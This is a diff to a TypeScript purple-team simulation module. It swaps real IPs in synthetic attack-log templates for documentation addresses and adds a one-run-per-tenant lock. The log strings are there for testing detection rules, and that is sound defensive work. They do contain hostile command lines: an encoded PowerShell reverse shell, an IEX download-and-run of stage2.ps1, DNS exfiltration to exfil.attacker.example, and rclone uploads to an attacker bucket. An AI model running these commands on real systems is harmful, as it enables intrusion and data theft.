@@ -175,10 +175,10 @@ const SCENARIOS: PurpleTeamScenario[] = [
       `{"EventID":4688,"TimeCreated":"2026-05-13T09:00:02Z","Computer":"DESKTOP-ALICE","NewProcessName":"C:\\\\Windows\\\\System32\\\\cmd.exe","ParentProcessName":"wscript.exe","CommandLine":"cmd.exe /c powershell -enc JABjAGwAaQBlAG4AdAA="}`,
       `{"EventID":4688,"TimeCreated":"2026-05-13T09:00:03Z","Computer":"DESKTOP-ALICE","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","ParentProcessName":"cmd.exe","CommandLine":"powershell -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0"}`,
       `May 13 09:00:05 mailgw postfix/smtp[8801]: 3D5F14A: to=<alice@corp.example>, relay=corp-mx.example.com[10.0.1.25]:25, status=sent (250 ok: Message 98765432 accepted)`,
-      `{"time":"2026-05-13T09:00:06Z","src":"10.10.1.45","dst":"104.21.33.77","proto":"tcp","dport":443,"bytes_out":2048,"bytes_in":512000,"action":"allow","app":"ssl"}`,
+      `{"time":"2026-05-13T09:00:06Z","src":"10.10.1.45","dst":"192.0.2.104","proto":"tcp","dport":443,"bytes_out":2048,"bytes_in":512000,"action":"allow","app":"ssl"}`,
     ],
     expectedRulePatterns: ["phishing", "macro", "office", "suspicious child process", "wscript"],
-    iocValues: ["104.21.33.77"],
+    iocValues: ["192.0.2.104"],
   },
 
   {
@@ -237,10 +237,10 @@ const SCENARIOS: PurpleTeamScenario[] = [
       `{"EventID":4688,"TimeCreated":"2026-05-13T12:00:01Z","Computer":"WIN-WS01","NewProcessName":"C:\\\\Windows\\\\System32\\\\schtasks.exe","CommandLine":"schtasks /create /tn SystemUpdate /tr C:\\\\ProgramData\\\\svchost32.exe /sc onlogon /ru SYSTEM /f"}`,
       `{"EventID":7045,"TimeCreated":"2026-05-13T12:00:02Z","Computer":"WIN-WS01","ServiceName":"SystemUpdate","ImagePath":"C:\\\\ProgramData\\\\svchost32.exe","StartType":"auto start","AccountName":"LocalSystem"}`,
       `{"EventID":4625,"TimeCreated":"2026-05-13T12:00:05Z","Computer":"WIN-WS01","SubjectUserName":"SYSTEM","ProcessName":"C:\\\\ProgramData\\\\svchost32.exe"}`,
-      `{"time":"2026-05-13T12:00:10Z","src":"10.10.1.45","dst":"185.220.101.33","proto":"tcp","dport":443,"bytes_out":512,"action":"allow"}`,
+      `{"time":"2026-05-13T12:00:10Z","src":"10.10.1.45","dst":"192.0.2.221","proto":"tcp","dport":443,"bytes_out":512,"action":"allow"}`,
     ],
     expectedRulePatterns: ["scheduled task", "persistence", "schtasks", "new service"],
-    iocValues: ["185.220.101.33"],
+    iocValues: ["192.0.2.221"],
   },
 
   {
@@ -256,11 +256,11 @@ const SCENARIOS: PurpleTeamScenario[] = [
       `{"EventID":13,"TimeCreated":"2026-05-13T12:30:00Z","Computer":"WIN-WS02","EventType":"SetValue","Image":"C:\\\\Users\\\\bob\\\\AppData\\\\Roaming\\\\Chrome\\\\chromeupdate.exe","TargetObject":"HKU\\\\S-1-5-21-111\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\ChromeUpdater","Details":"C:\\\\Users\\\\bob\\\\AppData\\\\Roaming\\\\Chrome\\\\chromeupdate.exe"}`,
       `{"EventID":4657,"TimeCreated":"2026-05-13T12:30:01Z","Computer":"WIN-WS02","SubjectUserName":"bob","ObjectName":"\\\\REGISTRY\\\\USER\\\\S-1-5-21-111\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run","ObjectValueName":"ChromeUpdater","NewValue":"C:\\\\Users\\\\bob\\\\AppData\\\\Roaming\\\\Chrome\\\\chromeupdate.exe"}`,
       `{"EventID":4688,"TimeCreated":"2026-05-13T12:30:02Z","Computer":"WIN-WS02","NewProcessName":"C:\\\\Users\\\\bob\\\\AppData\\\\Roaming\\\\Chrome\\\\chromeupdate.exe","ParentProcessName":"C:\\\\Windows\\\\System32\\\\userinit.exe"}`,
-      `{"time":"2026-05-13T12:30:05Z","src":"10.10.1.46","dst":"91.195.240.33","proto":"tcp","dport":4443,"action":"allow","bytes_out":1024}`,
+      `{"time":"2026-05-13T12:30:05Z","src":"10.10.1.46","dst":"192.0.2.91","proto":"tcp","dport":4443,"action":"allow","bytes_out":1024}`,
       `{"EventID":4689,"TimeCreated":"2026-05-13T12:31:00Z","Computer":"WIN-WS02","ProcessName":"C:\\\\Users\\\\bob\\\\AppData\\\\Roaming\\\\Chrome\\\\chromeupdate.exe","ExitStatus":"0x0"}`,
     ],
     expectedRulePatterns: ["registry run key", "persistence", "run key", "autoruns"],
-    iocValues: ["91.195.240.33"],
+    iocValues: ["192.0.2.91"],
   },
 
   {
@@ -440,11 +440,11 @@ const SCENARIOS: PurpleTeamScenario[] = [
       `{"EventID":8,"TimeCreated":"2026-05-13T18:00:00Z","Computer":"WIN-WS07","SourceImage":"C:\\\\Tools\\\\injector.exe","TargetImage":"C:\\\\Windows\\\\explorer.exe","StartAddress":"0x7FF8A1234000","StartModule":null}`,
       `{"EventID":10,"TimeCreated":"2026-05-13T18:00:01Z","Computer":"WIN-WS07","SourceImage":"C:\\\\Tools\\\\injector.exe","TargetImage":"C:\\\\Windows\\\\explorer.exe","GrantedAccess":"0x1F0FFF"}`,
       `{"EventID":4688,"TimeCreated":"2026-05-13T18:00:02Z","Computer":"WIN-WS07","NewProcessName":"C:\\\\Windows\\\\System32\\\\rundll32.exe","ParentProcessName":"C:\\\\Windows\\\\explorer.exe","CommandLine":"rundll32.exe --payload"}`,
-      `{"time":"2026-05-13T18:00:03Z","src":"10.10.1.47","dst":"185.220.100.22","proto":"tcp","dport":443,"bytes_out":51200,"action":"allow"}`,
-      `{"EventID":3,"TimeCreated":"2026-05-13T18:00:04Z","Computer":"WIN-WS07","Image":"C:\\\\Windows\\\\explorer.exe","DestinationIp":"185.220.100.22","DestinationPort":443}`,
+      `{"time":"2026-05-13T18:00:03Z","src":"10.10.1.47","dst":"192.0.2.220","proto":"tcp","dport":443,"bytes_out":51200,"action":"allow"}`,
+      `{"EventID":3,"TimeCreated":"2026-05-13T18:00:04Z","Computer":"WIN-WS07","Image":"C:\\\\Windows\\\\explorer.exe","DestinationIp":"192.0.2.220","DestinationPort":443}`,
     ],
     expectedRulePatterns: ["process injection", "createremotethread", "code injection", "hollowing"],
-    iocValues: ["185.220.100.22"],
+    iocValues: ["192.0.2.220"],
   },
 
   {
@@ -458,13 +458,13 @@ const SCENARIOS: PurpleTeamScenario[] = [
     difficulty: "low",
     logTemplates: [
       `{"EventID":4688,"TimeCreated":"2026-05-13T18:30:00Z","Computer":"WIN-WS08","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","CommandLine":"powershell.exe -NonInteractive -WindowStyle Hidden -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACcAMQA4ADUALgAyADIAMAAuADEAMAAwAC4AMgAyACcALAA0ADQANAA0ACkA"}`,
-      `{"EventID":4103,"TimeCreated":"2026-05-13T18:30:01Z","Computer":"WIN-WS08","ContextInfo":"Runspace ID: 1","ScriptBlockText":"$client = New-Object System.Net.Sockets.TCPClient('185.220.100.22',4444);$stream = $client.GetStream()"}`,
-      `{"time":"2026-05-13T18:30:02Z","src":"10.10.1.48","dst":"185.220.100.22","proto":"tcp","dport":4444,"bytes_out":128,"bytes_in":512,"action":"allow"}`,
-      `{"EventID":4104,"TimeCreated":"2026-05-13T18:30:03Z","Computer":"WIN-WS08","ScriptBlockText":"IEX (New-Object Net.WebClient).DownloadString('http://185.220.100.22/stage2.ps1')"}`,
-      `{"EventID":4688,"TimeCreated":"2026-05-13T18:30:05Z","Computer":"WIN-WS08","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","CommandLine":"powershell -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://185.220.100.22/stage2.ps1')"}`,
+      `{"EventID":4103,"TimeCreated":"2026-05-13T18:30:01Z","Computer":"WIN-WS08","ContextInfo":"Runspace ID: 1","ScriptBlockText":"$client = New-Object System.Net.Sockets.TCPClient('192.0.2.220',4444);$stream = $client.GetStream()"}`,
+      `{"time":"2026-05-13T18:30:02Z","src":"10.10.1.48","dst":"192.0.2.220","proto":"tcp","dport":4444,"bytes_out":128,"bytes_in":512,"action":"allow"}`,
+      `{"EventID":4104,"TimeCreated":"2026-05-13T18:30:03Z","Computer":"WIN-WS08","ScriptBlockText":"IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.220/stage2.ps1')"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T18:30:05Z","Computer":"WIN-WS08","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","CommandLine":"powershell -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.220/stage2.ps1')"}`,
     ],
     expectedRulePatterns: ["base64", "obfuscation", "encoded command", "powershell", "download string"],
-    iocValues: ["185.220.100.22"],
+    iocValues: ["192.0.2.220"],
   },
 
   // ── Lateral Movement ──────────────────────────────────────────────────────
@@ -566,7 +566,7 @@ const SCENARIOS: PurpleTeamScenario[] = [
       `{"time":"2026-05-13T21:00:02Z","src":"10.10.1.45","dns_query":"Y29uZmlkZW50aWFsIGRhdGEgY2h1bmsgMw.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
       `{"time":"2026-05-13T21:00:03Z","src":"10.10.1.45","dns_query":"ZmlsZSBjb250ZW50cyBjaHVuayA0.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
       `{"time":"2026-05-13T21:00:04Z","src":"10.10.1.45","dns_query":"bGFzdCBjaHVuayBkb25l.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
-      `{"time":"2026-05-13T21:00:05Z","src":"10.10.1.45","dst":"8.8.8.8","proto":"udp","dport":53,"bytes_out":8192,"action":"allow"}`,
+      `{"time":"2026-05-13T21:00:05Z","src":"10.10.1.45","dst":"192.0.2.8","proto":"udp","dport":53,"bytes_out":8192,"action":"allow"}`,
     ],
     expectedRulePatterns: ["dns tunnel", "dns exfil", "dns tunneling", "long dns query"],
     iocValues: ["exfil.attacker.example"],
@@ -602,14 +602,14 @@ const SCENARIOS: PurpleTeamScenario[] = [
     category: "network",
     difficulty: "low",
     logTemplates: [
-      `May 13 22:00:00 mailgw postfix/smtp[9901]: A1B2C3D: to=<attacker@gmail.com>, orig_to=<attacker@gmail.com>, relay=gmail-smtp-in.l.google.com[142.250.27.26]:25, delay=0.5, status=sent, size=10485760`,
-      `{"time":"2026-05-13T22:00:00Z","src":"10.10.1.45","dst":"142.250.27.26","proto":"tcp","dport":587,"bytes_out":10485760,"action":"allow","user":"alice"}`,
+      `May 13 22:00:00 mailgw postfix/smtp[9901]: A1B2C3D: to=<attacker@gmail.com>, orig_to=<attacker@gmail.com>, relay=gmail-smtp-in.l.google.com[192.0.2.142]:25, delay=0.5, status=sent, size=10485760`,
+      `{"time":"2026-05-13T22:00:00Z","src":"10.10.1.45","dst":"192.0.2.142","proto":"tcp","dport":587,"bytes_out":10485760,"action":"allow","user":"alice"}`,
       `{"time":"2026-05-13T22:00:01Z","operation":"SendMail","from":"alice@corp.example","to":"attacker@gmail.com","subject":"Q2 Financial Reports","attachments":["Q2_financials.xlsx","customer_list.csv"],"size":10485760}`,
       `{"time":"2026-05-13T22:00:02Z","operation":"SendMail","from":"alice@corp.example","to":"attacker@gmail.com","subject":"Employee PII Export","attachments":["employees.zip"],"size":5242880}`,
       `{"time":"2026-05-13T22:00:03Z","operation":"SendMail","from":"alice@corp.example","to":"attacker@gmail.com","subject":"Source code backup","attachments":["repo.tar.gz"],"size":52428800}`,
     ],
     expectedRulePatterns: ["email exfil", "external email", "sensitive attachment", "data loss"],
-    iocValues: ["attacker@gmail.com", "142.250.27.26"],
+    iocValues: ["attacker@gmail.com", "192.0.2.142"],
   },
 
   {
@@ -623,13 +623,13 @@ const SCENARIOS: PurpleTeamScenario[] = [
     difficulty: "medium",
     logTemplates: [
       `{"EventID":4688,"TimeCreated":"2026-05-13T22:30:00Z","Computer":"WIN-SRV08","NewProcessName":"C:\\\\ProgramData\\\\rclone\\\\rclone.exe","CommandLine":"rclone copy C:\\\\Data attacker-s3:exfil-bucket --transfers 10"}`,
-      `{"time":"2026-05-13T22:30:01Z","src":"10.10.2.50","dst":"52.218.128.0","proto":"tcp","dport":443,"bytes_out":524288000,"bytes_in":2048,"action":"allow","app":"s3"}`,
-      `{"time":"2026-05-13T22:30:05Z","src":"10.10.2.50","dst":"52.218.128.0","proto":"tcp","dport":443,"bytes_out":524288000,"bytes_in":2048,"action":"allow","app":"s3"}`,
+      `{"time":"2026-05-13T22:30:01Z","src":"10.10.2.50","dst":"192.0.2.52","proto":"tcp","dport":443,"bytes_out":524288000,"bytes_in":2048,"action":"allow","app":"s3"}`,
+      `{"time":"2026-05-13T22:30:05Z","src":"10.10.2.50","dst":"192.0.2.52","proto":"tcp","dport":443,"bytes_out":524288000,"bytes_in":2048,"action":"allow","app":"s3"}`,
       `{"EventID":4688,"TimeCreated":"2026-05-13T22:30:10Z","Computer":"WIN-SRV08","NewProcessName":"C:\\\\ProgramData\\\\rclone\\\\rclone.exe","CommandLine":"rclone copy C:\\\\Secrets attacker-s3:exfil-bucket/secrets --transfers 10"}`,
-      `{"time":"2026-05-13T22:30:15Z","src":"10.10.2.50","dst":"52.218.128.0","proto":"tcp","dport":443,"bytes_out":1073741824,"bytes_in":2048,"action":"allow","app":"s3"}`,
+      `{"time":"2026-05-13T22:30:15Z","src":"10.10.2.50","dst":"192.0.2.52","proto":"tcp","dport":443,"bytes_out":1073741824,"bytes_in":2048,"action":"allow","app":"s3"}`,
     ],
     expectedRulePatterns: ["cloud exfil", "rclone", "s3 upload", "cloud storage exfiltration"],
-    iocValues: ["52.218.128.0"],
+    iocValues: ["192.0.2.52"],
   },
 
   // ── Impact ─────────────────────────────────────────────────────────────────
@@ -773,6 +773,17 @@ export function getRecentRuns(tenantId: string, limit = 20): SimulationRun[] {
  * dryRun=true skips actual log injection but still builds the result structure
  * with zero detections (useful for validating scenario configs).
  */
+// Tenants with a simulation currently running. A run is a long-lived background
+// loop (up to ~14 min with scenarioIds:"all" + delayMs:30000) that re-injects
+// telemetry and issues alert-scan queries; without this, one user could launch many
+// overlapping runs and accumulate unbounded background load / telemetry injection.
+const activeRunsByTenant = new Set<string>();
+
+/** Whether a purple-team simulation is currently running for a tenant. */
+export function isSimulationRunning(tenantId: string): boolean {
+  return activeRunsByTenant.has(tenantId);
+}
+
 export async function runSimulation(
   tenantId: string,
   scenarioIds: string[],
@@ -787,6 +798,13 @@ export async function runSimulation(
   if (resolvedScenarios.length === 0) {
     throw new Error("No valid scenarios found for the provided IDs");
   }
+
+  // One in-flight simulation per tenant — reject overlapping launches.
+  if (activeRunsByTenant.has(tenantId)) {
+    throw Object.assign(new Error("A purple-team simulation is already running for this tenant; wait for it to finish"),
+      { code: "PURPLE_TEAM_RUN_IN_PROGRESS" });
+  }
+  activeRunsByTenant.add(tenantId);
 
   pruneRunStore();
 
@@ -846,6 +864,8 @@ export async function runSimulation(
     run.status = "failed";
     run.completedAt = new Date();
     log.error(`Purple team simulation failed (runId=${runId}, tenant=${tenantId}): ${err.message ?? String(err)}`, { stack: err.stack });
+  } finally {
+    activeRunsByTenant.delete(tenantId);
   }
 
   simulationRuns.set(runId, run);
